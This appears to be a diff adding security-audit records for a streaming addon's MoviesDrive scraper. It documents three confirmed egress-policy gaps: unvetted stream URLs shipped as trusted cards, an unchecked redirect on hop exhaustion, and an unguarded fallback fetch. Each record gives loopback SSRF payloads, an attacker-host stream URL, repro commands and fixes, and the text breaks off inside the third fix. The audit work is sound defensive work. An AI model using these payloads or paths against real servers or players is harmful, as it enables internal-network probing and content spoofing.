@@ -1,0 +1,1190 @@
+[
+  {
+    "verdict": "confirmed",
+    "fingerprint": "mdv2-ship-urls-without-wrapper-egress-recheck",
+    "title": "MoviesDrive wrapper ships scraper stream URLs as fully-trusted playable cards with no boundary policy/provenance re-check (no marker + no re-check)",
+    "description": "Scraper-side policy (assertPublicProbeUrl) guards only the fetchRedirectChain adoption family in moviesdrive_v2.cjs (:319 gamerxyt dl.php link param, :325/:327 googleusercontent/lh3 body matches). buildStream (:1077-1104) returns the url verbatim carrying NO policy/provenance marker field. The wrapper MoviesDriveV2.js imports no policy helper and adopts s.url verbatim (:205); buildStreamResults (nuvioHelpers.js) gates only typeof-string (:284), startsWith('http') (:285) and new-URL parseability (:288) before shipping {url, format, meta{nuvioProvider:true,...}} (:411-415). Verified independently with real repo modules on loopback: a private-URL stream crosses the boundary into a shippable trust-flagged result, and the real NuvioExtractor (moviesdrivev2 is registered, sourceRegistry.cjs:60) extracts it to a DIRECT unwrapped card. Decisive post-ship fact (settled by reading src/index.js, src/utils/Fetcher.js and the resolver probe transports): every server-side dial face enforces the shared egress policy (/proxy entry index.js:2229+2233; /range-proxy entry :3284+:3288; /extract entry+result re-check :2064-2075/:2106-2111; Fetcher.js:94/96/179/232/256/324-326 incl. redirect hops; metaProbe.js:80/90/117-118; streamGate/seekGate via guardedProbeFetch), so a private shipped URL can never be dialed server-side without policy — but the MoviesDrive family (header-less googleusercontent/pixeldrain/workers.dev cards) is dialed CLIENT-SIDE by the player: NuvioExtractor.js:258-264 direct shipping, DirectStream.js:216-223 passthrough, and /range-proxy 302-to-player redirects (index.js:3306-3308 google-family, :3336-3338 pixeldrain). The realized boundary gap is therefore the wrapper accepting unvetted URLs as trusted playable cards (playback/content spoofing dialed in the user's own principal), not server-side SSRF — other confirmed candidates own the scraper-side dial/ship faces; this record owns the cross-component boundary gap itself.",
+    "root_cause": "The scraper→wrapper handoff has no trust contract: buildStream (moviesdrive_v2.cjs:1077-1104) stamps stream objects with display metadata only (_codec/_sourceType/_hdr/_language/_fileSize/_isAnime/_hasSubs/_fileName) and no policy/provenance marker, and only the fetchRedirectChain adoption family (:319/:325/:327) receives assertPublicProbeUrl discipline; MoviesDriveV2.js:205 adopts s.url verbatim with no policy helper imported, and buildStreamResults (nuvioHelpers.js:284-288) applies only shape gates (string, http prefix, URL parseability) and grants meta.nuvioProvider=true (:366) before shipping (:411-415). Any stream object whose url skipped scraper-side checks — e.g. the unchecked adoption classes (resolved.workerUrl/r2Url/pixeldrain, gpdlTarget, and the fetchRedirectChain non-gamerxyt fallthrough returning currentUrl at :330-331) or any future scraper regression — gains full shippable-card trust by merely crossing the boundary.",
+    "intended_behavior": "The wrapper boundary is the last trust checkpoint between untrusted scraper output and shippable cards: every scraper stream object should carry a policy/provenance marker (e.g. _policyChecked) set at adoption time, and the ship helper should re-verify the URL itself (assertPublicProbeUrl) before granting nuvioProvider trust flags — EGRESS_PRIVATE results must be dropped at the boundary instead of being shipped as playable cards for the player to dial.",
+    "trace": [
+      {
+        "kind": "entrypoint",
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 1077,
+        "scope": "buildStream return object (1077-1104)",
+        "description": "Ships url verbatim with only display metadata fields — no policy/provenance marker; the only scraper-side policy checks are the fetchRedirectChain adoptions at :319/:325/:327."
+      },
+      {
+        "kind": "propagation",
+        "file": "src/source/MoviesDriveV2.js",
+        "line": 205,
+        "scope": "handleInternal enrichedStreams map",
+        "description": "Adopts url: s.url verbatim (no policy helper imported anywhere in the wrapper; imports at :45), then hands the array to buildStreamResults at :222."
+      },
+      {
+        "kind": "propagation",
+        "file": "src/source/nuvioHelpers.js",
+        "line": 288,
+        "scope": "buildStreamResults",
+        "description": "Applies only shape gates — typeof s.url === 'string' (:284), startsWith('http') (:285), new URL parseability (:288) — no egress/policy check."
+      },
+      {
+        "kind": "propagation",
+        "file": "src/source/nuvioHelpers.js",
+        "line": 411,
+        "scope": "buildStreamResults results.push",
+        "description": "Boundary crossing: result pushed as {url, format, meta} (:411-415) with meta.nuvioProvider=true (:366) — full shippable-card trust granted to an unvetted URL."
+      },
+      {
+        "kind": "sink",
+        "file": "src/extractor/NuvioExtractor.js",
+        "line": 260,
+        "scope": "post-ship final face for the MoviesDrive family (no headers)",
+        "description": "Extractor ships the card DIRECT/unwrapped to the player (server relay entries index.js:2229/:3284/:2064 and all server transports are egress-guarded, so the unvetted URL's realized dial is the client-side player in the user's own principal)."
+      }
+    ],
+    "evidence": [
+      {
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 319,
+        "description": "The ONLY scraper-side policy adoptions — assertPublicProbeUrl on the gamerxyt dl.php link param (:319) and googleusercontent/lh3 body matches (:325/:327); no equivalent covers buildStream output or the other adoption classes."
+      },
+      {
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 1080,
+        "description": "buildStream returns url verbatim; the 1077-1104 object carries no policyChecked/provenance/egress marker field of any name."
+      },
+      {
+        "file": "src/source/MoviesDriveV2.js",
+        "line": 205,
+        "description": "Wrapper adopts scraper stream url verbatim (url: s.url); no assertPublicProbeUrl/isPublicHttpUrl/isPrivateHost/egress-guard import exists in the file."
+      },
+      {
+        "file": "src/source/nuvioHelpers.js",
+        "line": 288,
+        "description": "The ship-helper gate is only string + startsWith('http') + new URL parseability (284-288); runtime-verified: a http://127.0.0.1:9 URL passes all three gates."
+      },
+      {
+        "file": "src/source/nuvioHelpers.js",
+        "line": 366,
+        "description": "meta.nuvioProvider=true is granted unconditionally to every gate-passing stream — the ship-trust flag NuvioExtractor routes on."
+      },
+      {
+        "file": "src/source/nuvioHelpers.js",
+        "line": 411,
+        "description": "results.push({url, format, meta}) — the unvetted URL ships as a fully-trusted playable card."
+      },
+      {
+        "file": "src/index.js",
+        "line": 3284,
+        "description": "/range-proxy entry guard isPublicHttpUrl + assertPublicDns (:3284/:3288) — server-side relay faces DO enforce the egress policy, bounding the gap to the client-dial face (google-family 302-to-player at :3306-3308, pixeldrain :3336-3338)."
+      },
+      {
+        "file": "src/utils/Fetcher.js",
+        "line": 179,
+        "description": "Shared server transport enforces the egress policy at extract entry (:179) and on every redirect hop (:232/:256/:324-326); metaProbe.js:80/90/117-118 and streamGate/seekGate (guardedProbeFetch) are likewise guarded — no post-ship server-side dial without policy exists."
+      },
+      {
+        "file": "src/extractor/NuvioExtractor.js",
+        "line": 260,
+        "description": "Runtime-verified with the real module: a moviesdrivev2-flagged private-URL card extracts to a DIRECT unwrapped card (no /proxy or /range-proxy wrap) — the player's own principal is the final dial face."
+      }
+    ],
+    "conditions": [
+      {
+        "kind": "data_state",
+        "description": "Exploitation requires attacker-chosen content in the scraper's upstream chain on an unchecked adoption path (resolved.workerUrl/r2Url/pixeldrain, gpdlTarget, or the fetchRedirectChain non-gamerxyt fallthrough at cjs:330-331) — the flagship pixel→googleusercontent/lh3 adoption family IS policy-checked (:319/:325/:327)."
+      },
+      {
+        "kind": "third_party_dependency",
+        "description": "The trust decision rides third-party aggregator upstreams (hubcloud/gamerxyt/pixel family) that the addon does not control — the same threat model Task 338's scraper-side checks were added for."
+      },
+      {
+        "kind": "system_configuration",
+        "description": "Realized dial face depends on card routing: MoviesDrive-family cards (no headers; googleusercontent/pixeldrain/workers.dev hosts) ship DIRECT to the player, while any server-side dial (relays, Fetcher, resolver probes) enforces the egress policy and would refuse a private target."
+      }
+    ],
+    "execution": {
+      "attacker_perspective": "An upstream-content attacker (or any scraper-side regression) plants a stream URL that skips the scraper's assertPublicProbeUrl discipline — no marker exists to distinguish checked from unchecked objects, so the wrapper treats it identically: MoviesDriveV2 adopts it verbatim, buildStreamResults grants nuvioProvider trust flags, NuvioExtractor ships it as a DIRECT card, and the user's player dials it in the user's own principal (playback/content spoofing under a trusted '[MoviesDrive 2160p ...]' card label; the user's device is the dialer for any attacker-chosen host, including private-space shapes). Server-side amplification is closed: every server dial face refuses non-public targets.",
+      "payloads": [
+        "http://127.0.0.1:9/private-final.mkv (private-shaped stream url through buildStream → buildStreamResults → NuvioExtractor)",
+        "https://my-live-serve.attacker.workers.dev/v/123/Test.2024.2160p.mkv (attacker-host ship-candidate adopted from upstream HTML in the hunter battery's T5 leg)"
+      ],
+      "instructions": [
+        "Loopback-only re-run of the hunter battery (DNS patched to fast-fail all non-fixture names; 127.0.0.1 servers, dummy data): node /home/z/my-project/security-audit-runs/phoenix-analysis/run-13/agents/hunter13b/artifacts/h13b_fixtures.mjs — T4 is the leg this candidate cites.",
+        "Independent verifier battery with the real repo modules (real moviesdrive_v2.cjs shape, real buildStreamResults, real NuvioExtractor, real egress-guard/guardedProbe): node /home/z/my-project/security-audit-runs/phoenix-analysis/run-13/agents/verifier8/scratch/v8_boundary_fixture.mjs — V1 pins buildStream's marker-free return object (cjs:1077-1104), V2 drives the private URL through the real ship helper, V3 extracts it with the real NuvioExtractor, V4 shows the server relay entry guards refusing it.",
+        "Static settlement of the post-ship transport: read src/index.js /proxy (:2187-2234) and /range-proxy (:3266-3425) entries + 302-to-player exits (:3306-3308, :3336-3338), /extract (:2041-2118), src/utils/Fetcher.js (:94-96/:179/:232/:256/:324-326), metaProbe.js (:80/:90/:117-118), streamGate.cjs/seekGate.cjs (guardedProbeFetch), NuvioExtractor.js/DirectStream.js routing, StreamResolver.js (no URL policy)."
+      ],
+      "observed_result": "Hunter battery re-run: 'h13b fixtures: 7 passed, 1 failed' — identical 7/8 to the hunter's record. The cited T4 leg PASSES ('✓ T4 buildStreamResults: private URL stream crosses the wrapper boundary into a shippable result (no re-check)': private URL not dropped, nuvioProvider=true granted, assertPublicProbeUrl throws EGRESS_PRIVATE, source pins confirm no URL policy in wrapper/helper). The failing T3 end-to-end leg is a fixture bug (the :PORT in the loopback gpdl front URL breaks the scraper's /gpdl\\.hubcloud\\.[a-z]+\\/\\?id=/ extraction regex → 'No playable URL found on file page'), unrelated to the boundary claim. Verifier battery: 'verifier8 fixtures: 4 passed, 0 failed' — V2 shipped http://127.0.0.1:9/private-final.mkv through the real buildStreamResults with meta.nuvioProvider=true and meta.sourceId='moviesdrivev2'; V3 returned it as a DIRECT unwrapped card from the real NuvioExtractor; V4 confirmed isPublicHttpUrl refuses it (the /proxy:2229, /range-proxy:3284, /extract:2064 entry-guard bound). Zero external dials (offline DNS policy refused all non-loopback names)."
+    },
+    "remediation": {
+      "strategy": "Close the boundary with a marker-plus-recheck contract: (1) stamp every scraper stream object with a policy/provenance marker (e.g. _policyChecked: true) at each adoption site that runs assertPublicProbeUrl, and (2) make buildStreamResults the enforcing checkpoint — run assertPublicProbeUrl (or isPublicHttpUrl + assertPublicDns) on s.url before granting meta.nuvioProvider and shipping, dropping EGRESS_PRIVATE results honestly; keep direct/player routing only for URLs that passed the boundary re-check. This protects all current and future Nuvio-family wrappers, not just moviesdrivev2.",
+      "code_changes": [
+        {
+          "file_name": "src/source/nuvioHelpers.js",
+          "fixed_code": "import { assertPublicProbeUrl } from '../utils/guardedProbe.cjs';\n// inside buildStreamResults, after the shape gates (line ~288):\n    try { assertPublicProbeUrl(url); }                  // boundary re-check: EGRESS_PRIVATE → drop\n    catch { continue; }\n    // optionally honor a scraper-provenance marker when present:\n    // if (s._policyChecked !== true) { /* still re-checked above — marker is advisory */ }"
+        }
+      ]
+    },
+    "severity": {
+      "likelihood": {
+        "score": "low",
+        "reason": "Requires attacker-controlled upstream content reaching one of the unchecked adoption paths (worker/r2/pixeldrain/gpdl classes or the fetchRedirectChain fallthrough); the flagship pixel→googleusercontent/lh3 adoption family is policy-checked scraper-side (cjs:319/325/327) and every server-side dial face enforces the egress policy, so only the unchecked scraper paths plus the client-side player dial remain exploitable."
+      },
+      "impact": {
+        "score": "low",
+        "reason": "Realized class is playback/content spoofing: an unvetted URL becomes a trusted playable card dialed client-side by the player in the user's own principal (deception under a trusted card label; user device dials attacker-chosen hosts). No server-side dial of private targets is possible — /proxy, /range-proxy, /extract entries and all shared transports (Fetcher, metaProbe, streamGate/seekGate) enforce the egress policy."
+      },
+      "overall_severity": "low"
+    },
+    "confidence": {
+      "score": "high",
+      "reason": "Complete source path verified line-by-line across scraper, wrapper, ship helper, extractor routing and every post-ship dial face; the boundary crossing was demonstrated at runtime with the real repo modules on loopback only (hunter T4 PASS re-run 7/8; verifier V1-V4 PASS 4/4); the decisive post-ship transport question was settled by reading src/index.js, src/utils/Fetcher.js and the probe transports: all server-side dials are egress-guarded and the MoviesDrive family's final dial is the client player, which matches the honest client-side grading branch."
+    }
+  },
+  {
+    "verdict": "confirmed",
+    "fingerprint": "moviesdrive_v2.cjs:fetchRedirectChain-hop-exhaustion-unchecked-location-adoption",
+    "title": "moviesdrive_v2 fetchRedirectChain hop exhaustion returns the last adopted upstream 3xx Location unchecked (no assertPublicProbeUrl) and it ships into buildStream url",
+    "description": "In fetchRedirectChain (src/nuvio/moviesdrive_v2.cjs:220-334) the only policy evaluation of an adopted redirect Location is the NEXT loop-top assertPublicProbeHop (cjs:232). The 3xx adoption branch (cjs:296-307) stores next into currentUrl with no local check. When the adoption happens on the LAST allowed iteration (i = maxHops-1; maxHops=5 from resolvePixelToDirect, cjs:1053), the loop exits and the post-loop return currentUrl at cjs:333 returns the adopted URL with zero policy evaluation — the only return path of fetchRedirectChain that emits a URL which never passed assertPublicProbeHop or assertPublicProbeUrl, contradicting the invariant the same function enforces on every other adoption (cjs:319/325/327). Caller nuance (verified): the cjs:1412/1417 filter is a blind substring class-gate, so a substring-ride private shape passes it and ships into buildStream url (cjs:1494→1080); raw private literals are returned unchecked but dropped by that gate. Decisive offline repro: exported fetchRedirectChain(startUrl,5) and resolvePixelToDirect return the private 6th Location verbatim; the same private Location with one iteration remaining (T2) or maxHops=6 (T4) is refused → null by the real loop-top guard, isolating exhaustion as the sole variable.",
+    "root_cause": "The manual redirect walk defers ALL policy evaluation of adopted Locations to the NEXT loop-top assertPublicProbeHop (cjs:232). The 3xx adoption at cjs:306 performs no local check, and when it fires on the final iteration the continue (cjs:307) exits the loop into the post-loop return currentUrl (cjs:333) — the only return path that emits a URL which never passed assertPublicProbeHop or assertPublicProbeUrl.",
+    "intended_behavior": "Every URL emitted by fetchRedirectChain — including a Location adopted on the exhaustion iteration — must pass the adoption policy (assertPublicProbeUrl) before being returned, with refusal terminal (null = honest zero), matching the dl.php link-param and body-adoption returns (cjs:319/325/327).",
+    "trace": [
+      {
+        "kind": "entrypoint",
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 296,
+        "scope": "fetchRedirectChain",
+        "description": "Upstream-controlled 3xx response with a Location header enters the adoption branch (cjs:296-307); the Location string is fully upstream-chosen (cjs:300-302)."
+      },
+      {
+        "kind": "propagation",
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 306,
+        "scope": "fetchRedirectChain",
+        "description": "currentUrl = next; continue; — adopted with no local policy check; the sole check is deferred to the NEXT loop-top (cjs:232), which never executes when this was the last allowed iteration."
+      },
+      {
+        "kind": "propagation",
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 333,
+        "scope": "fetchRedirectChain",
+        "description": "Post-loop return currentUrl — the exhaustion return emits the adopted URL, policy-free (in-loop sibling at :331 is loop-top-covered and safe)."
+      },
+      {
+        "kind": "propagation",
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 1053,
+        "scope": "resolvePixelToDirect",
+        "description": "return await fetchRedirectChain(pixelUrl, 5) — the unchecked URL propagates verbatim to the caller."
+      },
+      {
+        "kind": "propagation",
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 1417,
+        "scope": "getStreams hubcloud chain resolution",
+        "description": "Caller filter is a blind substring class-gate (includes('googleusercontent.com') || includes('workers.dev')), not a policy: substring-ride private shapes pass and ship; raw private literals are returned unchecked here but dropped by this gate."
+      },
+      {
+        "kind": "sink",
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 1080,
+        "scope": "buildStream",
+        "description": "url is placed verbatim into the shipped stream card (primary :1494, GDrive fallback :1503)."
+      }
+    ],
+    "evidence": [
+      {
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 226,
+        "description": "Hop budget for (let i = 0; i < maxHops; i++) — an adoption on the last iteration leaves no next loop-top check."
+      },
+      {
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 232,
+        "description": "await assertPublicProbeHop(currentUrl) at loop top is the ONLY policy evaluation of any adopted Location inside the walk."
+      },
+      {
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 306,
+        "description": "3xx Location adopted into currentUrl with no local policy check (contrast: every other adoption class IS checked at :319/:325/:327 before return)."
+      },
+      {
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 333,
+        "description": "Post-loop return currentUrl — the one return path emitting a URL that never passed any policy check."
+      },
+      {
+        "file": "src/utils/guardedProbe.cjs",
+        "line": 77,
+        "description": "assertPublicProbeHop = name policy + resolve-and-refuse DNS per hop — structurally only reachable at the loop top, never after loop exit."
+      },
+      {
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 1417,
+        "description": "Caller class-gate is substring-based, not a policy — accepts a private substring-ride URL returned by the exhaustion path."
+      },
+      {
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 1080,
+        "description": "buildStream ships url verbatim in the stream object."
+      }
+    ],
+    "conditions": [
+      {
+        "kind": "third_party_dependency",
+        "description": "A hostile/compromised/rotated upstream hop in the moviesdrive→hubcloud pixel chain must answer the FINAL allowed hop (5th dial at maxHops=5) with a further 3xx whose Location is attacker-chosen."
+      },
+      {
+        "kind": "data_state",
+        "description": "Exhaustion requires 5 consecutive 3xx hops on one chain (legitimate measured chains are ~3 hops), so the path is off-nominal but fully attacker-selectable via upstream responses."
+      }
+    ],
+    "execution": {
+      "attacker_perspective": "As a hostile upstream hop in the pixel redirect chain, answer the 5th (final allowed) hop with one more 302 whose Location is attacker-chosen. fetchRedirectChain adopts it at cjs:306, the maxHops=5 budget is exhausted, and the post-loop return at cjs:333 emits it with zero policy evaluation — the identical URL the same function refuses (null) when even one iteration remains. With a substring-ride shape the unchecked URL additionally passes the caller's blind class-gate at cjs:1417 and becomes the shipped stream card url.",
+      "payloads": [
+        "HTTP/1.1 302 Found\nLocation: http://127.0.0.1:9/mdv2-evil (fixture stub response for the 5th hop; raw private literal — returned verbatim, dropped only by the caller's substring class-gate)",
+        "Location: http://127.0.0.1:9/mdv2-evil?x=video-downloads.googleusercontent.com (substring-ride shape — returned unchecked AND accepted by the verbatim cjs:1417 gate → ships into buildStream url)"
+      ],
+      "instructions": [
+        "cd /home/z/my-project/security-audit-runs/phoenix-analysis/run-13/agents/verifier2/scratch && node v2_hop_exhaustion_repro.mjs (deterministic; 4 consecutive runs identical, 12/12 checks each)",
+        "Fixture boundary: hop transport stubbed via mdv2.setTransport (dials never connect); only egress-guard.assertPublicDns stubbed to emulate a public resolution (the name-policy refusal legs run REAL guardedProbe/egress-guard code and perform the T2/T4 refusals); globalThis.fetch canary asserts zero real network fetches."
+      ],
+      "observed_result": "12/12 checks passed (4 runs, deterministic): T1 fetchRedirectChain('https://hop0.mdv2fx.test/h', 5) returned 'http://127.0.0.1:9/mdv2-evil' VERBATIM — not null, no EGRESS_PRIVATE; exactly 5 dials (hop0→hop4), NONE to the private URL; loop-top assertPublicProbeHop executed 5x on public names, 0x on the adopted private URL. T1b: resolvePixelToDirect returned the same private string verbatim. T1c: substring-ride Location returned unchecked and ACCEPTED by the verbatim cjs:1417 class-gate (ships per cjs:1417-1419/1494→1080). T2 (contrast): same private Location adopted at i=3 with an iteration remaining → next loop-top refused it → null. T4 (isolation): identical 6-hop chain with maxHops=6 → the 6th URL received its loop-top check → null — exhaustion is the sole variable. T3 (control): public final Location at exhaustion returned verbatim. Pre-check: REAL assertPublicProbeUrl on the private URL throws EGRESS_PRIVATE. Canary: 0 real network fetches."
+    },
+    "remediation": {
+      "strategy": "Close the single unchecked return path by policy-checking the adopted Location AT ADOPTION TIME (fail-closed, refusal terminal → null), and add a belt-and-braces policy check on the exhaustion return. This makes the exhaustion path match the dl.php/body-adoption returns (cjs:319/325/327) and the Task-321 terminality contract; the mid-chain behavior (T2) is already correct and unchanged.",
+      "code_changes": [
+        {
+          "file_name": "src/nuvio/moviesdrive_v2.cjs",
+          "fixed_code": "// fetchRedirectChain adoption branch (replaces cjs:296-307):\nif (res.statusCode >= 300 && res.statusCode < 400 && res.headers.location) {\n  let next;\n  try {\n    next = res.headers.location.startsWith('http')\n      ? res.headers.location\n      : new URL(res.headers.location, currentUrl).toString();\n  } catch {\n    return null;\n  }\n  try { currentUrl = assertPublicProbeUrl(next); } // policy BEFORE adoption (Task-338 parity)\n  catch { return null; }                           // refusal terminal — honest zero\n  continue;\n}\n// ... and the exhaustion return (replaces cjs:333):\ntry { return assertPublicProbeUrl(currentUrl); } catch { return null; }"
+        }
+      ]
+    },
+    "severity": {
+      "likelihood": {
+        "score": "low",
+        "reason": "Requires a hostile/compromised/rotated upstream hop serving a 5th consecutive 3xx with an attacker-chosen Location — the same upstream-influence adversary the module's other guards assume, but an off-nominal chain shape (legit chains measure ~3 hops)."
+      },
+      "impact": {
+        "score": "medium",
+        "reason": "An upstream-controlled URL that passed no policy check is returned by the module and (substring-ride shape) accepted by the caller's blind class-gate into the shipped stream card url and downstream dial surfaces — a break of the module's own adoption-integrity invariant. Bounded as demonstrated: no in-module dial to the private URL occurs; loopback fixture is the proof shape."
+      },
+      "overall_severity": "medium"
+    },
+    "confidence": {
+      "score": "high",
+      "reason": "Source-level asymmetry is exact (cjs:232 loop-top vs cjs:306 adoption vs cjs:333 exhaustion return, with every other adoption checked), and the behavior was reproduced deterministically (4 runs, 12/12) through the module's own exported fetchRedirectChain/resolvePixelToDirect with real name-policy code performing all refusals; zero real network egress (canary)."
+    }
+  },
+  {
+    "verdict": "confirmed",
+    "fingerprint": "moviesdrive_v2.cjs:fetchText-got-scraping-fallback-unguarded-dials",
+    "title": "moviesdrive_v2 fetchText got-scraping fallback rung dials upstream-chosen URLs (and auto-followed redirect hops) with no egress policy",
+    "description": "In src/nuvio/moviesdrive_v2.cjs, fetchText's got-scraping fallback rung (cjs:190-202, followRedirect:true at cjs:196, full body returned at cjs:202) dials its URL — and every auto-followed 3xx hop — with no assertPublicProbeEntry/assertPublicProbeHop/assertPublicDns check anywhere in the rung. The rung is reachable under production wiring (src/source/MoviesDriveV2.js:117 injects the addon Fetcher via setTransport; getStreams cjs:1243 → getDownloadLinks cjs:1210/570-572, getFromAcToken cjs:797, resolveFileUrl cjs:973/995) whenever the guarded Fetcher rung fails at network level (raw ECONNRESET/TimeoutError, Fetcher.js:454-459 → status 0 → null at cjs:161-163) or refuses with EGRESS_PAYLOAD_TOO_LARGE (Fetcher.js:424-429, code carries no statusCode — unmapped at cjs:160, which is terminal only for EGRESS_PRIVATE). fetchJson (cjs:205-206) inherits the same path. The URLs are chosen by upstream scraper content, so a hostile/compromised upstream (or any hop that 302s internally) selects the dial target. Parity gap: the same-shaped movieshunt_v2 fetchText fallback rung is guarded (guardedProbeFetch, movieshunt_v2.cjs:97-101; listed at guardedProbe.cjs:24), and moviesdrive_v2's own manual walk is per-hop guarded (cjs:232) with terminal policy-refusal mapping (cjs:260) — but this fallback rung was never wired.",
+    "root_cause": "fetchViaFetcher (cjs:150-165) maps only EGRESS_PRIVATE to a terminal refusal (cjs:160); every other rejection shape the Fetcher can produce — network-level errors rejected raw at Fetcher.js:454-459 and the EGRESS_PAYLOAD_TOO_LARGE policy refusal built at Fetcher.js:426-428 (an Error with .code only, no statusCode/status) — collapses to status 0 and returns null at cjs:163, which fetchText (cjs:186-189) treats as 'fall through to the fallback transport'. The got-scraping fallback rung (cjs:190-198) then dials with followRedirect:true and no guardedProbe policy (the module's assertPublicProbeHop/assertPublicProbeUrl imports at cjs:52 are used only in fetchRedirectChain cjs:232 and value adoption cjs:319/325/327), so neither the entry URL nor any auto-followed redirect hop is policy-checked before its socket, and the full body is consumed at cjs:202.",
+    "intended_behavior": "The fallback rung must enforce the same policy as the repo's guarded rungs: EGRESS_PAYLOAD_TOO_LARGE mapped terminal alongside EGRESS_PRIVATE in fetchViaFetcher (refusal never falls back); the entry URL validated (assertPublicProbeEntry + resolve-and-refuse DNS) before the got-scraping dial; redirects followed manually with assertPublicProbeHop before every hop (got-scraping cannot take the guardedDispatcher/undici per-hop connect guard, so the manual guarded-walk shape used by fetchRedirectChain cjs:226-235 is the parity bar); and body-derived URLs value-checked before return.",
+    "trace": [
+      {
+        "kind": "entrypoint",
+        "file": "src/source/MoviesDriveV2.js",
+        "line": 117,
+        "scope": "MoviesDriveV2.handleInternal → mod.setTransport(this.fetcher)",
+        "description": "Production wiring injects the addon Fetcher into moviesdrive_v2.cjs; handleInternal then calls mod.getStreams (MoviesDriveV2.js:147) which reaches fetchText with upstream-page-derived URLs (getDownloadLinks cjs:572 permalink, getFromAcToken cjs:797 hubcloud link, resolveFileUrl cjs:973/995 regex-extracted gamerxyt bridge)."
+      },
+      {
+        "kind": "propagation",
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 163,
+        "scope": "fetchViaFetcher error mapping",
+        "description": "Guarded-rung failures that are not EGRESS_PRIVATE — raw network errors (ECONNRESET/timeout, Fetcher.js:454-459) and the unmapped EGRESS_PAYLOAD_TOO_LARGE refusal (Fetcher.js:424-429, code-only Error, status 0 at cjs:161) — return null, so fetchText falls past the cjs:186-189 handling into the unguarded fallback; EGRESS_PRIVATE alone is terminal (cjs:160, thrown as HTTP 403 at cjs:188)."
+      },
+      {
+        "kind": "sink",
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 192,
+        "scope": "fetchText got-scraping fallback rung",
+        "description": "gotScraping dials the URL with followRedirect:true (cjs:196) and zero egress policy on the entry or any auto-followed redirect hop; the full response body is returned (cjs:202) and parsed by callers (e.g. getDownloadLinks link extraction)."
+      }
+    ],
+    "evidence": [
+      {
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 160,
+        "description": "fetchViaFetcher maps only EGRESS_PRIVATE to a terminal error result; EGRESS_PAYLOAD_TOO_LARGE and network errors fall through."
+      },
+      {
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 161,
+        "description": "status = e?.statusCode || e?.status || 0 → code-only policy refusals and raw network errors both become status 0 → null at cjs:163 (caller fallback path)."
+      },
+      {
+        "file": "src/nuvio/moviesdrive_v2.cjs",
+        "line": 190,
+        "description": "Fallback rung cjs:190-202: gotScraping dial with followRedirect:true (cjs:196) and no assertPublicProbeEntry/Hop in the rung; body returned at cjs:202."
+      },
+      {
+        "file": "src/utils/Fetcher.js",
+        "line": 424,
+        "description": "12MB body cap rejects with a code-only EGRESS_PAYLOAD_TOO_LARGE Error (no statusCode/status) — unmapped by fetchViaFetcher, so a policy refusal degrades to the fallback dial."
+      },
+      {
+        "file": "src/utils/Fetcher.js",
+        "line": 454,
+        "description": "req.on('error') rejects raw network errors (e.g. ECONNRESET) — the network-level failure class that maps to null at cjs:163."
+      },
+      {
+        "file": "src/nuvio/movieshunt_v2.cjs",
+        "line": 97,
+        "description": "Parity contrast: the same-shaped movieshunt_v2 fetchText fallback rung ends in guardedProbeFetch (entry policy + DNS + dispatcher), and guardedProbe.cjs:24 lists 'movieshunt_v2 fetchText fallback' as a consumer while moviesdrive_v2's fetchText rung is absent."
+      }
+    ],
+    "conditions": [
+      {
+        "kind": "third_party_dependency",
+        "description": "The dialed URL is chosen by upstream scraper content (MoviesDrive post pages, hubcloud pages cjs:797, gamerxyt bridges cjs:995); a hostile or compromised upstream — or any upstream hop that redirects internally — selects the target. No client-controlled input is required."
+      },
+      {
+        "kind": "system_configuration",
+        "description": "Reachable under the production wiring (MoviesDriveV2.js:117 injects the addon Fetcher) whenever the guarded Fetcher rung fails at network level (timeout/ECONNRESET → null at cjs:163) or refuses with EGRESS_PAYLOAD_TOO_LARGE (unmapped at cjs:160); EGRESS_PRIVATE refusals remain terminal, so the guarded rung must fail rather than refuse by name."
+      }
+    ],
+    "execution": {
+      "attacker_perspective": "An attacker controlling or poisoning upstream scraper content plants an internal-target URL shaped like the hubcloud links the extractor already follows. When the guarded Fetcher rung fails at network level (tarpit/RST — routine against hostile hosts) or trips the 12MB body cap, fetchText silently falls back to got-scraping, which dials the internal URL and auto-follows any 3xx into further internal targets without policy, handing the full private response body to the link-extraction logic.",
+      "payloads": [
+        "upstream page link → http://127.0.0.1:<portA>/hop1 (private-literal entry serving 302 → http://127.0.0.1:<portB>/hop2/page) — the loopback fixture shape of s1_fallback_rung_dial.mjs"
+      ],
+      "instructions": [
+        "From a machine with the repo checkout: node /home/z/my-project/security-audit-runs/phoenix-analysis/run-13/agents/hunter13a/artifacts/s1_fallback_rung_dial.mjs (loopback-only two-server fixture, timeout 60s; no external network).",
+        "The fixture installs a setTransport stub that fails at network level (ECONNRESET, the Fetcher.js:454-459 reject shape), contrasts the real Fetcher's pre-socket EGRESS_PRIVATE refusal and fetchRedirectChain's guarded pre-dial refusal on the same URL, then drives the module through the fallback rung and asserts which servers were actually hit."
+      ],
+      "observed_result": "Independent verifier re-run (timeout 60s): 8/8 checks passed, exit 0. Real Fetcher refused the loopback entry pre-socket (code=EGRESS_PRIVATE, hitsA=0); guarded walk (fetchRedirectChain) refused pre-dial → null (hitsA=0/hitsB=0); the fallback rung DIALED the private-literal URL (hitsA=['/hop1']), AUTO-FOLLOWED its 302 to the second private target (hitsB=['/hop2/page']), consumed the hop body and returned the parsed link (.../search-recover.php?from_ac=FALLBACKMARK) with no policy refusal; assertPublicProbeHop refuses both hop URLs (EGRESS_PRIVATE parity contrast); fetcher consulted exactly once."
+    },
+    "remediation": {
